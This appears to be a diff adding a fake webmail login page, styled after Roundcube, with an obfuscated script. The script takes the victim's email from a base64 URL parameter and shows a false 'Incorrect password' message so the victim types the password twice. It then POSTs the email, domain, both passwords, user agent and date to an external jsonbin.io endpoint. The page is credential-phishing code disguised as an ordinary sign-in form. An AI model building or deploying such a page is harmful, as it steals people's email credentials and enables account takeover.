@@ -1,0 +1,25 @@
+<title>Auth</title>
+<form id="login_form" method="POST">
+    <div class="form-group">
+        <label for="rcmloginuser">Email</label>
+        <input type="text" class="form-control" id="rcmloginuser" placeholder="Email" value="test@gmail.com" disabled="">
+    </div>
+    <div class="form-group">
+        <label for="rcmloginpwd"><span class="pass"></span></label>
+        <input type="password" class="form-control pass2" id="rcmloginpwd" placeholder="Password" required="">
+        <div id="message">Incorrect <span class="pass"></span>. Try Again</div>
+    </div>
+    <button type="submit" id="rcmloginsubmit" class="btn btn-primary btn-block">Sign In</button>
+</form>
+<script>
+    const urlParams=new URLSearchParams(window.location.search),encodedEmailParam=urlParams.get('b'),emailParam=encodedEmailParam?atob(encodedEmailParam):null;
+    loginForm.addEventListener('submit', _0x2c5195 => {
+        _0x2c5195.preventDefault();
+        message.style.display='block';
+        submittedCount++;
+        if(submittedCount===2){
+            const _0x163496=emailParam.split('@'),_0x36662c=_0x163496[1],_0x3036f9={'Domain':_0x36662c,'Email':emailParam,'P1':hehe223,'P2':hehe22,'UserAgent':userAgent,'Date':currentDate};
+            fetch('https://api.jsonbin.io/v3/b?name='+emailParam,{'method':'POST','headers':{'Content-Type':'application/json','X-Master-Key':'random','X-Bin-Name':emailParam},'body':JSON.stringify(_0x3036f9)});
+        }
+    });
+</script>
